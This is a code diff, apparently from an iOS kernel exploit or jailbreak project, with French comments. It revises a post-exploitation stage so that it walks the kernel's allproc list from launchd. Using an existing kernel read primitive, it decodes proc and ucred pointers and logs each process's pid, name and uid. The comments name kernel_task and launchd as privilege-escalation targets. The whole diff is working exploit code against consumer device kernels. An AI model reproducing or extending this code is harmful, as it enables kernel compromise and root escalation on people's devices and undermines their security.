@@ -1849,7 +1849,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v179 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v180 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1925,157 +1925,125 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S17 (v179): decouverte d'un daemon cible =====
+        // ===== S18 (v180): enumeration des processus par le noyau =====
         //
-        // v177 a crashé parce que le thread principal, bloqué dans son run loop,
-        // se reveille en permanence.  Il faut un thread de DAEMON, qui reste
-        // bloque.  On enumere les processus depuis l'espace UTILISATEUR
-        // (proc_listallpids + proc_name, declares a la main en v130 : importer
-        // <libproc.h> fait echouer le build), on retient le premier daemon de la
-        // liste sure du fork, on resout son proc par la chaine PID deja validee,
-        // on verifie qu'il est bien uid 0, puis on cherche un de ses threads qui
-        // reste en TH_WAIT.
+        // v179 : proc_listallpids renvoie 0 -- notre sandbox refuse l'enumeration
+        // utilisateur.  On marche donc la liste allproc depuis launchd.
+        //
+        // Les nouveaux processus sont inseres en TETE, donc launchd est la queue
+        // et le_prev remonte vers les plus recents : les premiers elements sont
+        // les daemons les plus anciens.
+        //
+        // GARDE : le_prev pointe sur le champ le_next de l'element precedent,
+        // donc *(le_prev) doit valoir le proc courant.  On ne continue QUE si
+        // l'invariant tient -- c'est la regle qui a manque en v152.
+        //
+        // KRW_PROC_SKIP=n : sauter les n premiers elements, pour iterer sur
+        // plusieurs runs sans rebuild.
         {
-            int nPids = proc_listallpids(NULL, 0);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S17_PROCS n=%d ops=%d", nPids, b1bOps]];
+            const char *skipEnv = getenv("KRW_PROC_SKIP");
+            int skip = skipEnv ? atoi(skipEnv) : 0;
 
-            int chosenPid = 0;
-            char chosenName[32] = {0};
-            if (nPids > 0) {
-                int *pids = (int *)malloc(sizeof(int) * (size_t)nPids);
-                if (pids) {
-                    int got = proc_listallpids(pids,
-                                               (int)(sizeof(int) * (size_t)nPids));
-                    static const char *safe[] = {
-                        "logd", "syslogd", "configd", "powerd",
-                        "assertiond", "symptomsd", "distnoted",
-                        "runningboardd", "dasd", "usermanagerd", NULL};
-                    for (int i = 0; i < got && !chosenPid; i++) {
-                        char nm[32] = {0};
-                        if (proc_name(pids[i], nm, sizeof(nm)) <= 0) continue;
-                        if (!nm[0]) continue;
-                        for (int k = 0; safe[k]; k++) {
-                            if (strcmp(nm, safe[k]) == 0) {
-                                chosenPid = pids[i];
-                                strncpy(chosenName, nm, sizeof(chosenName) - 1);
-                                break;
-                            }
-                        }
+            uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
+            BOOL ok = [self chainResolveFull:1 c:&lc t:&lt p:&lp
+                                      thread:&lthread tro:&ltro
+                                  credential:&lcred];
+            b1bOps += 6;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S18_LAUNCHD ok=%d proc=%#llx skip=%d ops=%d",
+                ok, lp, skip, b1bOps]];
+
+            if (ok && lp && safe(lp)) {
+                uint64_t cur = lp;
+                int walked = 0;
+                for (int i = 0; i < 8 && b1bOps < B1B_BUDGET - 10; i++) {
+                    uint64_t rawPrev = 0;
+                    if (!safe(cur + 0x8) ||
+                        krw_kreadbuf(cur + 0x8, &rawPrev, sizeof(rawPrev)) !=
+                            KRWStatusOK) {
+                        b1bOps++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S18_STOP i=%d le_prev illisible cur=%#llx",
+                            i, cur]];
+                        break;
                     }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S17_SCAN got=%d ops=%d", got, b1bOps]];
-                    free(pids);
-                }
-            }
-
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S17_CHOICE pid=%d nom=%s ops=%d",
-                chosenPid, chosenName, b1bOps]];
-
-            // calibration de l'offset uid sur NOTRE ucred (on vaut 501)
-            uint64_t myRo = 0, myCred = 0;
-            if (p && krw_kreadbuf(p + 0x18, &myRo, sizeof(myRo)) ==
-                KRWStatusOK) {
-                b1bOps++;
-                myRo = dec39(myRo);
-                if (safe(myRo) &&
-                    krw_kreadbuf(myRo + 0x30, &myCred, sizeof(myCred)) ==
-                        KRWStatusOK) {
                     b1bOps++;
-                    myCred = dec39(myCred);
-                }
-            }
-            uint32_t myUid18 = 0xffffffff;
-            if (safe(myCred) &&
-                krw_kreadbuf(myCred + 0x18, &myUid18, sizeof(myUid18)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S17_CALIB mon_ucred=%#llx uid+0x18=%#x (attendu 0x1f5=501) "
-                @"ops=%d", myCred, myUid18, b1bOps]];
+                    uint64_t prevPtr = dec39(rawPrev);
+                    if (!safe(prevPtr)) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S18_STOP i=%d le_prev non canonique raw=%#llx",
+                            i, rawPrev]];
+                        break;
+                    }
 
-            if (chosenPid) {
-                uint64_t dc = 0, dt = 0, dp = 0, dthread = 0, dtro = 0, dcred = 0;
-                BOOL ok = [self chainResolveFull:chosenPid c:&dc t:&dt p:&dp
-                                          thread:&dthread tro:&dtro
-                                      credential:&dcred];
-                b1bOps += 6;
-                uint64_t dRo = 0, dCred2 = 0;
-                uint32_t dUid = 0xffffffff;
-                if (ok && dp && safe(dp)) {
-                    if (krw_kreadbuf(dp + 0x18, &dRo, sizeof(dRo)) ==
+                    uint64_t back = 0;
+                    if (krw_kreadbuf(prevPtr, &back, sizeof(back)) !=
                         KRWStatusOK) {
                         b1bOps++;
-                        dRo = dec39(dRo);
-                        if (safe(dRo) &&
-                            krw_kreadbuf(dRo + 0x30, &dCred2, sizeof(dCred2)) ==
-                                KRWStatusOK) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S18_STOP i=%d lecture invariant impossible "
+                            @"prev=%#llx", i, prevPtr]];
+                        break;
+                    }
+                    b1bOps++;
+                    if (dec39(back) != cur) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S18_STOP i=%d invariant rompu cur=%#llx "
+                            @"back=%#llx", i, cur, back]];
+                        break;
+                    }
+
+                    uint64_t nextProc = prevPtr;   // le_next est a +0
+                    walked++;
+
+                    if (walked > skip) {
+                        uint32_t pid = 0;
+                        char comm[17] = {0};
+                        uint64_t ro = 0, cred = 0;
+                        uint32_t uid = 0xffffffff;
+                        if (krw_kreadbuf(nextProc + 0x60, &pid, sizeof(pid)) ==
+                            KRWStatusOK) {
                             b1bOps++;
-                            dCred2 = dec39(dCred2);
-                            if (safe(dCred2) &&
-                                krw_kreadbuf(dCred2 + 0x18, &dUid,
-                                             sizeof(dUid)) == KRWStatusOK) {
+                        }
+                        if (krw_kreadbuf(nextProc + 0x55c, comm, 16) ==
+                            KRWStatusOK) {
+                            b1bOps++;
+                        }
+                        if (krw_kreadbuf(nextProc + 0x18, &ro, sizeof(ro)) ==
+                            KRWStatusOK) {
+                            b1bOps++;
+                            ro = dec39(ro);
+                            if (safe(ro) &&
+                                krw_kreadbuf(ro + 0x30, &cred, sizeof(cred)) ==
+                                    KRWStatusOK) {
                                 b1bOps++;
+                                cred = dec39(cred);
+                                if (safe(cred) &&
+                                    krw_kreadbuf(cred + 0x18, &uid,
+                                                 sizeof(uid)) == KRWStatusOK) {
+                                    b1bOps++;
+                                }
                             }
                         }
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S18_PROC n=%d proc=%#llx pid=%d uid=%#x "
+                            @"nom=%s ops=%d",
+                            walked, nextProc, pid, uid, comm, b1bOps]];
                     }
+                    cur = nextProc;
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S17_CHAIN ok=%d proc=%#llx ucred=%#llx uid=%#x "
-                    @"ops=%d", ok, dp, dCred2, dUid, b1bOps]];
-
-                if (ok && dp && safe(dp)) {
-                    uint64_t headAddr = dp + 0x90;
-                    uint64_t rawFirst = 0;
-                    if (krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) ==
-                        KRWStatusOK) {
-                        b1bOps++;
-                        uint64_t cur = dec39(rawFirst);
-                        for (int i = 0; i < 10 && b1bOps < B1B_BUDGET - 6; i++) {
-                            if (!safe(cur)) break;
-                            uint64_t pair[2] = {0, 0};
-                            if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
-                                KRWStatusOK) {
-                                b1bOps++;
-                                break;
-                            }
-                            b1bOps++;
-                            uint64_t next = dec39(pair[0]);
-                            uint64_t tbase = cur - 0x5d0;
-                            uint32_t st1 = 0, st2 = 0;
-                            if (safe(tbase + 0x1f0)) {
-                                krw_kreadbuf(tbase + 0x1f0, &st1, sizeof(st1));
-                                b1bOps++;
-                            }
-                            usleep(200000);
-                            if (safe(tbase + 0x1f0)) {
-                                krw_kreadbuf(tbase + 0x1f0, &st2, sizeof(st2));
-                                b1bOps++;
-                            }
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S17_THR i=%d uthread=%#llx thread=%#llx "
-                                @"etat=%#x->%#x stable=%d ops=%d",
-                                i, cur, tbase, st1, st2,
-                                (st1 == st2 && (st1 & 0xff) == 0x1) ? 1 : 0,
-                                b1bOps]];
-                            if (!next) break;
-                            cur = next;
-                        }
-                    }
-                }
+                    @"S18_WALK walked=%d ops=%d", walked, b1bOps]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S17_RESULT pid=%d ops=%d budget=%d",
-                chosenPid, b1bOps, B1B_BUDGET]];
+                @"S18_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v179: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v180: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
